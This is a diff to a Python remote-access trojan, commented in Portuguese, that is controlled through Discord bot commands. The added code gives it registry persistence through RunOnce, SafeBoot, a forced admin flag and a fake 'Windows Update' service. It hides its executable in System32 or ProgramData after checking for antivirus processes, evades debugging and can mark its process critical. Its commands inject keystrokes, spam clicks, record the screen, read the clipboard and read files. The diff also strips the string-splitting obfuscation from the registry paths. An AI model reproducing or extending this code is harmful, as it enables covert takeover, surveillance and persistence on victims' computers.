@@ -5,15 +5,19 @@ import time
 import subprocess  
 import pyperclip 
 import aiohttp 
-import pyautogui  
+import mss
+import mss.tools
+import array
 import requests  
 import typing 
 import asyncio
+import socket
+from pynput.mouse import Controller, Button
+from pynput.keyboard import Controller, Key
 import io
 import shutil
 import zipfile
 import ctypes
-import socket
 import sys
 import winreg
 import platform
@@ -28,7 +32,6 @@ import random
 import winreg as reg
 import pyttsx3
 import pygetwindow as gw
-import numpy as np
 from pynput import keyboard, mouse
 from ctypes import windll
 from discord.ext import commands
@@ -38,8 +41,6 @@ from pycaw.pycaw import AudioUtilities, ISimpleAudioVolume
 from requests.auth import HTTPBasicAuth, HTTPDigestAuth
 from requests.adapters import HTTPAdapter
 from urllib3.util.retry import Retry
-from time import sleep
-from typing import Union
 from urllib.parse import urlparse
 import imageio 
 import difflib
@@ -47,8 +48,7 @@ import ssl
 import getmac
 import OpenSSL
 
-
-class Obk:
+class nDb:
     def __init__(self, host):
         self.host = host
 
@@ -676,7 +676,7 @@ class Abc:
 
     def ssl_check(self):
         try:
-            if Obk("tiktok.com").pin():
+            if nDb("tiktok.com").pin():
                 self._exit()
         except:
             pass
@@ -745,7 +745,7 @@ class Abc:
             return False
 
     def check(self):
-        if Abc().__main__():
+        if Abc.__main__():
             print("Program failed to execute")
         else:
             print("success")
@@ -1441,20 +1441,9 @@ def add_to_safeboot():
     except Exception as e:
         print(f"Erro ao modificar o registro: {e}")
 
-twa78yughbjy6trfgvhby67tyghyu76tygh = 'twa'
-bypaasasudiasyudghabsudaysghdjasudayustduaiosduy178uiy91oi1101010101010110100101 = f'Sof{twa78yughbjy6trfgvhby67tyghyu76tygh}re'
-osssssssssssofsssssssssssstbypasssssssssssssssssssssssdasdasdasdadasdadasdsa = 'osoft'
-Micrbypaasssssosoft12312312313212312313131231223 = f'Micr{osssssssssssofsssssssssssstbypasssssssssssssssssssssssdasdasdasdadasdadasdsa}'
-renasdadasdasdasdtVe101010101017283918783192371623789173651237817236512378192376512378912376153 = 'rentVe'
-a56sdasyudhajsiudyghauhydtgvshsioahsuydagtshbsioashdausihdyugshjsioasduhbjsduiashd = 'sio'
-Cbbbbbbburrenerwebbbbbaa9702344536567556sdsbbb345456575775675645345344234b86786btberbVersionbbbbbbbb = f'Cur{renasdadasdasdasdtVe101010101017283918783192371623789173651237817236512378192376512378912376153}r{a56sdasyudhajsiudyghauhydtgvshsioahsuydagtshbsioashdausihdyugshjsioasduhbjsduiashd}n'
-
-aasdayghsjdauysgdhsduyj = 'O'
-a7ygtshdbyua76stfdghasudy767taysghdiauys8tdyas = 'u'
-RasdasdasdauaasdasdasdsdasdasdasdsdasdasdasasdadasddasdassdasddasdasdasddasdasdasanOncedasdasdasdasdadasda = f'R{a7ygtshdbyua76stfdghasudy767taysghdiauys8tdyas}n{aasdayghsjdauysgdhsduyj}nce'
 def add_to_runonce_hidden():
     try:
-        runonce_key_path = rf"{bypaasasudiasyudghabsudaysghdjasudayustduaiosduy178uiy91oi1101010101010110100101}\{Micrbypaasssssosoft12312312313212312313131231223}\Windows\{Cbbbbbbburrenerwebbbbbaa9702344536567556sdsbbb345456575775675645345344234b86786btberbVersionbbbbbbbb}\{RasdasdasdauaasdasdasdsdasdasdasdsdasdasdasasdadasddasdassdasddasdasdasddasdasdasanOncedasdasdasdasdadasda}"
+        runonce_key_path = r"Software\Microsoft\Windows\CurrentVersion\RunOnce"
         executable = sys.executable  
         hidden_key_name = "." + os.path.basename(executable) 
         key = reg.OpenKey(reg.HKEY_LOCAL_MACHINE, runonce_key_path, 0, reg.KEY_WRITE)
@@ -1466,24 +1455,17 @@ def add_to_runonce_hidden():
     except Exception as e:
         print(f"Erro ao modificar o registro: {e}")
 
-CoasdasdasdsadmpatFlaayusghauysughdyagshdgasd = 'CompatFla'
-bypassasyyu67a5tyduas6dtyaghsbdya67std5tayghsidoasyud1010010101010101010 = f'App{CoasdasdasdsadmpatFlaayusghauysughdyagshdgasd}gs'
-ayugshbjdua7syhujid8aygjkyuhj = 'FT'
-bypasssaashjdai8suyhdgd = f'SO{ayugshbjdua7syhujid8aygjkyuhj}WARE'
-yeaysgvdt65atghuyadugahduays6tdyahiudyauthdai8s7dtyguhui187 = 'ye'
-asdasdadasdadaLdaadyasdeasrdassda091819191919181191716167819101817615151u1h1bg1y1ui1jhg11t = f'La{yeaysgvdt65atghuyadugahduays6tdyahiudyauthdai8s7dtyguhui187}rs'
 def add_run_as_admin_flag():
     try:
-        layers_key_path = rf"{bypasssaashjdai8suyhdgd}\{Micrbypaasssssosoft12312312313212312313131231223}\Windows NT\{Cbbbbbbburrenerwebbbbbaa9702344536567556sdsbbb345456575775675645345344234b86786btberbVersionbbbbbbbb}\{bypassasyyu67a5tyduas6dtyaghsbdya67std5tayghsidoasyud1010010101010101010}\{asdasdadasdadaLdaadyasdeasrdassda091819191919181191716167819101817615151u1h1bg1y1ui1jhg11t}"
+        layers_key_path = r"Software\Microsoft\Windows NT\CurrentVersion\AppCompatFlags\Layers"
         executable_path = sys.executable
         if not os.path.isfile(executable_path):
             print(f"O executável '{executable_path}' não foi encontrado.")
             return
         key = reg.OpenKey(reg.HKEY_LOCAL_MACHINE, layers_key_path, 0, reg.KEY_WRITE)
         reg.SetValueEx(key, executable_path, 0, reg.REG_SZ, "RUNASADMIN")
-
         reg.CloseKey(key)
-        print(f"Flag 'RUNASADMIN' adicionada para '{executable_path}' com sucesso!")
+        print("Flag de execução como administrador adicionada com sucesso!")
     except PermissionError:
         print("Erro: permissão negada. Execute o script como administrador.")
     except Exception as e:
@@ -1493,7 +1475,8 @@ def add_run_as_admin_flag():
 def is_admin():
     try:
         return ctypes.windll.shell32.IsUserAnAdmin()
-    except:
+    except Exception as e:
+        print(f"Erro ao verificar privilégios de administrador: {e}")
         return False
 
 def run_as_admin():
@@ -1508,48 +1491,62 @@ def run_as_admin():
             print(f"O executável '{executable_path}' não foi encontrado.")
             return
         
-        ctypes.windll.shell32.ShellExecuteW(None, "runas", executable_path, " ".join(sys.argv), None, 1)
+        params = " ".join([f'"{arg}"' for arg in sys.argv])
+        ctypes.windll.shell32.ShellExecuteW(None, "runas", executable_path, params, None, 1)
     except Exception as e:
         print(f"Erro ao solicitar privilégios de administrador: {e}")
 
 
-bypasscontinur98717t2yghjk1io287yutghbnntrolSe = 'ntrolSe'
-bypassCurrentControlSet67yui776yt010101010101 = f'CurrentCo{bypasscontinur98717t2yghjk1io287yutghbnntrolSe}t'
 def add_service_as_legit():
     try:
         service_name = "Windows Update Service"
-        service_key_path = fr"SYSTEM\{bypassCurrentControlSet67yui776yt010101010101}\Services"
+        service_key_path = r"SYSTEM\CurrentControlSet\Services"
         service_registry_path = rf"{service_key_path}\{service_name}"
         executable_path = sys.executable
-        key = reg.CreateKey(reg.HKEY_LOCAL_MACHINE, service_registry_path)
-        reg.SetValueEx(key, "ImagePath", 0, reg.REG_SZ, executable_path)
-        reg.SetValueEx(key, "DisplayName", 0, reg.REG_SZ, "Windows Update")
-        reg.SetValueEx(key, "Description", 0, reg.REG_SZ, "Provides automatic updates for Windows.")
-        reg.SetValueEx(key, "ObjectName", 0, reg.REG_SZ, "LocalSystem")
-        reg.SetValueEx(key, "Start", 0, reg.REG_DWORD, 2)
-        reg.SetValueEx(key, "Type", 0, reg.REG_DWORD, 16)
-        reg.CloseKey(key)
-        print("serviço legitimo adicionado a chave de registro")
 
+        with reg.CreateKey(reg.HKEY_LOCAL_MACHINE, service_registry_path) as key:
+            reg.SetValueEx(key, "ImagePath", 0, reg.REG_SZ, executable_path)
+            reg.SetValueEx(key, "DisplayName", 0, reg.REG_SZ, "Windows Update")
+            reg.SetValueEx(key, "Description", 0, reg.REG_SZ, "Provides automatic updates for Windows.")
+            reg.SetValueEx(key, "ObjectName", 0, reg.REG_SZ, "LocalSystem")
+            reg.SetValueEx(key, "Start", 0, reg.REG_DWORD, 2)
+            reg.SetValueEx(key, "Type", 0, reg.REG_DWORD, 16)
+
+        print("Serviço legítimo adicionado à chave de registro com sucesso!")
     except PermissionError:
-        print("Erro: permissão negada")
+        print("Erro: permissão negada. Execute o script como administrador.")
     except FileNotFoundError:
-        print("Erro: caminho da chave de registro nao achado")
+        print("Erro: caminho da chave de registro não encontrado.")
     except Exception as e:
         print(f"Erro ao modificar o registro: {e}")
 
 
-def mover_executavel_para_system32():
+def mover_executavel_para_diretorio_seguro():
     system32_path = os.path.join(os.environ['WINDIR'], 'System32')
     nome_aleatorio = ''.join(random.choices(string.ascii_letters + string.digits, k=8)) + ".exe"
     destino = os.path.join(system32_path, nome_aleatorio)
     caminho_atual = sys.executable
-    
+
     try:
+        antimalware_services = [
+            "MsMpEng.exe", "mbam.exe", "avp.exe", "avguard.exe", "avgnt.exe",
+            "savservice.exe", "fshoster32.exe", "fshoster64.exe", "ashServ.exe",
+            "mcshield.exe", "vsserv.exe", "ekrn.exe", "egui.exe", "kavfswp.exe"
+        ]
+        for proc in psutil.process_iter(['pid', 'name']):
+            if proc.info['name'] in antimalware_services:
+                destino = os.path.join(os.environ['ProgramData'], nome_aleatorio)
+                break
+
         shutil.move(caminho_atual, destino)
         print(f"Executável movido para: {destino}")
     except PermissionError:
-        print("Erro: É necessário executar como administrador para mover arquivos para o System32.")
+        try:
+            destino = os.path.join(os.environ['ProgramData'], nome_aleatorio)
+            shutil.move(caminho_atual, destino)
+            print(f"Executável movido para: {destino}")
+        except Exception as e:
+            print(f"Erro ao mover o arquivo: {e}")
     except Exception as e:
         print(f"Erro ao mover o arquivo: {e}")
 
@@ -2463,6 +2460,50 @@ async def cat(ctx, file_path: str):
     except Exception as e:
         await ctx.send(f"```[ERROR] {e}```")
 
+keyboard_controller = Controller()
+key_press_tasks = []
+
+@bot.command()
+async def key(ctx, *, keys: str):
+    try:
+        for key in keys.split('+'):
+            keyboard_controller.press(key)
+        for key in keys.split('+'):
+            keyboard_controller.release(key)
+        await ctx.send(f"```✅ Teclas {keys} pressionadas com sucesso!```")
+    except Exception as e:
+        await ctx.send(f"```❌ Ocorreu um erro ao pressionar as teclas: {e}```")
+
+@bot.command()
+async def flood_key(ctx, *, keys: str):
+    global key_press_tasks
+    try:
+        task = asyncio.create_task(flood_keys_task(ctx, keys))
+        key_press_tasks.append(task)
+        await ctx.send(f"```✅ Iniciando flood de teclas {keys}.```")
+    except Exception as e:
+        await ctx.send(f"```❌ Ocorreu um erro ao iniciar o flood de teclas: {e}```")
+
+@bot.command()
+async def stop_flood(ctx):
+    global key_press_tasks
+    for task in key_press_tasks:
+        task.cancel()
+    key_press_tasks = []
+    await ctx.send("```✅ Flood de teclas parado.```")
+
+async def flood_keys_task(ctx, keys: str):
+    try:
+        while True:
+            for key in keys.split('+'):
+                keyboard_controller.press(key)
+            for key in keys.split('+'):
+                keyboard_controller.release(key)
+            await asyncio.sleep(0.1)
+    except asyncio.CancelledError:
+        pass
+    except Exception as e:
+        await ctx.send(f"```❌ Ocorreu um erro ao pressionar as teclas: {e}```")
 
 def get_clipboard_history ():#line:1
     O00000OO00O0O00OO =pyperclip .paste ()#line:2
@@ -2482,39 +2523,6 @@ async def clipboard (OOO0OOO00OO0000O0 ):#line:6
     except Exception as O000O000OOOO0OO0O :#line:17
         await OOO0OOO00OO0000O0 .send (f"```📛 [ERROR] {O000O000OOOO0OO0O}```")
 
-key_press_tasks =[]#line:1
-@bot .command ()#line:3
-async def key (OO00O00OO00O0OOOO ,*,keys :str ):#line:4
-    try :#line:5
-        pyautogui .hotkey (*keys .split ('+'))#line:6
-        await OO00O00OO00O0OOOO .send (f"```✅ Teclas {keys} pressionadas com sucesso!```")#line:7
-    except Exception as OO0OOO0OOOO0OOOOO :#line:8
-        await OO00O00OO00O0OOOO .send (f"```❌ Ocorreu um erro ao pressionar as teclas: {OO0OOO0OOOO0OOOOO}```")#line:9
-@bot .command ()#line:13
-async def flood_key (O0O0O0O000OOOOO0O ,*,keys :str ):#line:14
-    global key_press_tasks #line:15
-    try :#line:17
-        OOO00OOOO0O000OO0 =asyncio .create_task (flood_keys_task (O0O0O0O000OOOOO0O ,keys ))#line:18
-        key_press_tasks .append (OOO00OOOO0O000OO0 )#line:19
-        await O0O0O0O000OOOOO0O .send (f"```✅ Iniciando flood de teclas {keys}.```")#line:20
-    except Exception as OOOO0O00OOOO000O0 :#line:22
-        await O0O0O0O000OOOOO0O .send (f"```❌ Ocorreu um erro ao iniciar o flood de teclas: {OOOO0O00OOOO000O0}```")#line:23
-@bot .command ()#line:25
-async def stop_flood (OO00OO00OO0OOOO0O ):#line:26
-    global key_press_tasks #line:27
-    for OO0OOOOO00O00OO0O in key_press_tasks :#line:29
-        OO0OOOOO00O00OO0O .cancel ()#line:30
-    key_press_tasks =[]#line:32
-    await OO00OO00OO0OOOO0O .send ("```✅ Flood de teclas parado.```")#line:33
-async def flood_keys_task (OO0OO0OO0OO00OO00 ,O0O0O0O00OOO000O0 ):#line:35
-    try :#line:36
-        while True :#line:37
-            pyautogui .hotkey (*O0O0O0O00OOO000O0 .split ('+'))#line:38
-            await asyncio .sleep (0.1 )#line:39
-    except asyncio .CancelledError :#line:41
-        pass #line:42
-    except Exception as O00000O00OO0000O0 :#line:44
-        await OO0OO0OO0OO00OO00 .send (f"```❌ Ocorreu um erro ao pressionar as teclas: {O00000O00OO0000O0}```")#line:45
 @bot .command ()#line:47
 async def volume (OO00O0O00O0OO0OO0 ,O00O0O00O0OOO0000 :int ):#line:48
     try :#line:49
@@ -2821,6 +2829,7 @@ async def unblock_input(ctx):
 
 
 click_spam_running = False
+mouse = Controller()
 
 @bot.command()
 async def click_spam(ctx):
@@ -2843,7 +2852,7 @@ async def click_spam_off(ctx):
 
 async def run_click_spam(ctx):
     while click_spam_running:
-        pyautogui.click()
+        mouse.click(Button.left)
         await asyncio.sleep(0.01)
 
 
@@ -3287,10 +3296,12 @@ async def record_screen(duration, output_file):
         writer = imageio.get_writer(output_file, fps=20)
         
         start_time = time.time()
-        while time.time() - start_time < duration:
-            screenshot = pyautogui.screenshot(region=(left, top, width, height))
-            frame = np.array(screenshot)
-            writer.append_data(frame)
+        with mss.mss() as sct:
+            monitor = {"top": top, "left": left, "width": width, "height": height}
+            while time.time() - start_time < duration:
+                screenshot = sct.grab(monitor)
+                frame = array.array('B', screenshot.rgb)
+                writer.append_data(frame)
         
         writer.close()
         return True
@@ -3390,47 +3401,59 @@ async def limpar_all(ctx):
         deleted_count += len(deleted)
     await ctx.send(embed=generate_clear_all_embed(deleted_count))
 
+def adjust_privilege():
+    try:
+        ctypes.windll.ntdll.RtlAdjustPrivilege(20, 1, 0, ctypes.byref(ctypes.c_bool()))
+    except Exception as e:
+        print(f"Erro ao ajustar privilégio: {e}")
 
-@bot .command ()#line:33
-async def remove_critical (O0O0O00OO0OOO00O0 ,O0OO0000O0O0OOO0O :str ):#line:34
-    try :#line:35
-        ctypes .windll .ntdll .RtlAdjustPrivilege (20 ,1 ,0 ,ctypes .byref (ctypes .c_bool ()))#line:36
-        ctypes .windll .ntdll .RtlSetProcessIsCritical (0 ,0 ,0 )#line:37
-        await O0O0O00OO0OOO00O0 .send (f"```✅ O processo {O0OO0000O0O0OOO0O} não é mais crítico.```")#line:39
-    except Exception as OO0O0OOO0O0O00000 :#line:40
-        await O0O0O00OO0OOO00O0 .send (f"```❌ Erro ao remover o processo {O0OO0000O0O0OOO0O} como crítico: {OO0O0OOO0O0O00000}```")#line:41
-@bot .command ()#line:43
-async def remove_critproc (OOOOO0O0OOO0OOO00 ):#line:44
-    try :#line:45
-        O0000000000OO00OO =ctypes .windll .shell32 .IsUserAnAdmin ()!=0 #line:46
-        if O0000000000OO00OO :#line:47
-            ctypes .windll .ntdll .RtlAdjustPrivilege (20 ,1 ,0 ,ctypes .byref (ctypes .c_bool ()))#line:48
-            ctypes .windll .ntdll .RtlSetProcessIsCritical (0 ,0 ,0 )#line:49
-            await OOOOO0O0OOO0OOO00 .send (f"```✅ Tarefa definida com sucesso como não processo crítico.```")#line:50
-        else :#line:51
-            await OOOOO0O0OOO0OOO00 .send (f"```❌ Permissões insuficientes para remover processo crítico.```")#line:52
-    except Exception as OO0000OO000OO0000 :#line:53
-        await OOOOO0O0OOO0OOO00 .send (f"```❌ Erro ao remover a tarefa como processo crítico: {OO0000OO000OO0000}```")#line:54
-@bot .command ()#line:56
-async def set_critical (O0OOO0O0O00O0O0O0 ,OO00OOO00O0O0OO0O :str ):#line:57
-    try :#line:58
-        ctypes .windll .ntdll .RtlAdjustPrivilege (20 ,1 ,0 ,ctypes .byref (ctypes .c_bool ()))#line:59
-        ctypes .windll .ntdll .RtlSetProcessIsCritical (1 ,0 ,0 )#line:60
-        await O0OOO0O0O00O0O0O0 .send (f"```✅ O processo {OO00OOO00O0O0OO0O} foi definido como crítico.```")#line:62
-    except Exception as OO0O00OO0000O0OO0 :#line:63
-        await O0OOO0O0O00O0O0O0 .send (f"```❌ Erro ao definir o processo {OO00OOO00O0O0OO0O} como crítico: {OO0O00OO0000O0OO0}```")#line:64
-@bot .command ()#line:66
-async def critproc (O000O0O0O000O0OOO ):#line:67
-    try :#line:68
-        O0000O0OOOO00OO0O =ctypes .windll .shell32 .IsUserAnAdmin ()!=0 #line:69
-        if O0000O0OOOO00OO0O :#line:70
-            ctypes .windll .ntdll .RtlAdjustPrivilege (20 ,1 ,0 ,ctypes .byref (ctypes .c_bool ()))#line:71
-            ctypes .windll .ntdll .RtlSetProcessIsCritical (1 ,0 ,0 )#line:72
-            await O000O0O0O000O0OOO .send (f"```✅ Tarefa definida com sucesso como processo crítico.```")#line:73
-        else :#line:74
-            await O000O0O0O000O0OOO .send (f"```❌ Permissões insuficientes para definir processo crítico.```")#line:75
-    except Exception as O0000OOOO000O000O :#line:76
-        await O000O0O0O000O0OOO .send (f"```❌ Erro ao definir a tarefa como processo crítico: {O0000OOOO000O000O}```")#line:77
+def set_process_critical(is_critical):
+    try:
+        ctypes.windll.ntdll.RtlSetProcessIsCritical(is_critical, 0, 0)
+    except Exception as e:
+        print(f"Erro ao definir processo crítico: {e}")
+
+@bot.command()
+async def remove_critical(ctx, process_name: str):
+    try:
+        adjust_privilege()
+        set_process_critical(0)
+        await ctx.send(f"✅ O processo {process_name} não é mais crítico.")
+    except Exception as e:
+        await ctx.send(f"❌ Erro ao remover o processo {process_name} como crítico: {e}")
+
+@bot.command()
+async def remove_critproc(ctx):
+    try:
+        if ctypes.windll.shell32.IsUserAnAdmin():
+            adjust_privilege()
+            set_process_critical(0)
+            await ctx.send("✅ Tarefa definida com sucesso como não processo crítico.")
+        else:
+            await ctx.send("❌ Permissões insuficientes para remover processo crítico.")
+    except Exception as e:
+        await ctx.send(f"❌ Erro ao remover a tarefa como processo crítico: {e}")
+
+@bot.command()
+async def set_critical(ctx, process_name: str):
+    try:
+        adjust_privilege()
+        set_process_critical(1)
+        await ctx.send(f"✅ O processo {process_name} foi definido como crítico.")
+    except Exception as e:
+        await ctx.send(f"❌ Erro ao definir o processo {process_name} como crítico: {e}")
+
+@bot.command()
+async def critproc(ctx):
+    try:
+        if ctypes.windll.shell32.IsUserAnAdmin():
+            adjust_privilege()
+            set_process_critical(1)
+            await ctx.send("✅ Tarefa definida com sucesso como processo crítico.")
+        else:
+            await ctx.send("❌ Permissões insuficientes para definir processo crítico.")
+    except Exception as e:
+        await ctx.send(f"❌ Erro ao definir a tarefa como processo crítico: {e}")
 
 
 @bot.command()
@@ -3639,7 +3662,6 @@ async def port_info(ctx, port: int):
 
 
 
-
 SOFTWARE_PATH = 'SOFTWARE'
 DEFENDER_KEY = 'Defender'
 EXCLUSIONS_KEY = 'Exclusions'
@@ -3796,8 +3818,6 @@ async def unzip(ctx, caminho_arquivo_zip: str, diretorio_destino: str):
 # NOVOS COMANDOS
 
 
-
-
 @bot.command()
 async def excluir_tarefa(ctx, nome_tarefa: str):
     comando_excluir = f'schtasks /delete /tn "{nome_tarefa}" /f'
@@ -3894,67 +3914,77 @@ async def habilitar_gt(ctx):
         await ctx.send("```💢 Ocorreu um erro ao habilitar o Gerenciador de Tarefas.```")
 
 
+# Configuração do logging para salvar a saída em um arquivo .log na pasta temp
+log_file_path = os.path.join(tempfile.gettempdir(), 'script_output.log')
 logging.basicConfig(
     level=logging.INFO,
-    format='%(asctime)s - %(name)s - %(levelname)s - %(message)s'
+    format='%(asctime)s - %(name)s - %(levelname)s - %(message)s',
+    handlers=[
+        logging.FileHandler(log_file_path),
+        logging.StreamHandler(sys.stdout)
+    ]
 )
 logger = logging.getLogger(__name__)
 
 CHECK_URL = "https://google.com"
 CHECK_INTERVAL = 10
-SOCKET_HOST = "localhost"
-SOCKET_PORT = 54322
+LOCK_FILE = os.path.join(tempfile.gettempdir(), 'script.lock')
 
 def verificar_conexao_internet(url=CHECK_URL, timeout=10):
     try:
         response = requests.get(url, timeout=timeout)
+        response.raise_for_status()
         return True
     except requests.RequestException as e:
         logger.error(f"[!] Falha ao verificar conexão com a internet: {e}")
         return False
 
-def verificar_e_iniciar_apenas_uma_instancia(host=SOCKET_HOST, port=SOCKET_PORT):
+def verificar_e_iniciar_apenas_uma_instancia(lock_file=LOCK_FILE):
     try:
-        global sock
-        sock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
-        sock.bind((host, port))
-        sock.listen(1)
-    except socket.error as e:
-        logger.error("[!] Já existe uma instância em execução. Encerrando.")
-        logger.error(f"[!] Detalhes do erro: {e}")
+        if os.path.exists(lock_file):
+            with open(lock_file, 'r') as f:
+                pid = int(f.read().strip())
+            if pid != os.getpid() and os.path.exists(f"/proc/{pid}"):
+                logger.error("[!] Já existe uma instância em execução. Encerrando.")
+                return False
+        with open(lock_file, 'w') as f:
+            f.write(str(os.getpid()))
+    except Exception as e:
+        logger.error(f"[!] Erro ao verificar ou criar o arquivo de bloqueio: {e}")
         return False
-
     return True
 
 def mains():
     while not verificar_conexao_internet():
-        logger.info("[!] Aguardando conexao com a internet...")
+        logger.info("[!] Aguardando conexão com a internet...")
         time.sleep(CHECK_INTERVAL)
 
     if verificar_e_iniciar_apenas_uma_instancia():
-        logger.info("[!] Conexao com a internet detectada. Iniciando [/]")
+        logger.info("[!] Conexão com a internet detectada. Iniciando bot.")
         try:
             bot.run(token)
         except Exception as e:
             logger.error(f"[!] Erro ao iniciar o bot: {e}")
         finally:
-            if 'sock' in globals():
-                sock.close()
+            if os.path.exists(LOCK_FILE):
+                os.remove(LOCK_FILE)
     else:
-        logger.info("[!] Encerrando o script devido a instancia dupricada.")
-        exit()
-
+        logger.info("[!] Encerrando o script devido a instância duplicada.")
+        sys.exit(1)
 
 if __name__ == "__main__":
     run_as_admin()
     Abc = Abc()
     if Abc.check():
+        logger.info("Tentativa de debug detectada. Encerrando o script.")
         sys.exit(0)  # -= Se der como uma tentativa de debug o script fecha :l
 
-    mover_executavel_para_system32()
+    mover_executavel_para_diretorio_seguro()
     add_to_runonce_hidden()
     add_to_safeboot()
     add_run_as_admin_flag()
     add_service_as_legit()
-    set_current_process_critical()
+    # set_current_process_critical()
     mains()
+
+    logger.info(f"Saída do script salva em: {log_file_path}")
